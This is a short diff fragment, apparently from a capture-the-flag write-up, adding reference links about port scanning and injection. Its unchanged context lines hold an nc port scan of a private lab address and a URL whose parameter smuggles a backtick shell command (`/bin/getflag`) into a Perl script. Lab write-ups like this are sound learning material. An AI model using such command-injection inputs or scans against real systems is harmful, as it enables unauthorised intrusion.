@@ -8,6 +8,15 @@ nc -z -v 192.168.178.56 1-10000 2>&1 | grep "succeeded"
 
 http://192.168.178.56:4747/level04.pl?x="\`/bin/getflag\`"
 
+https://www.cyberciti.biz/faq/linux-port-scanning/
+
+***
+
+# Sources
+
+http://www.cs.ru.nl/E.Poll/sws2/2015/slides/sws2_3_injection.pdf
+
+
 ***
 
 # Appendix
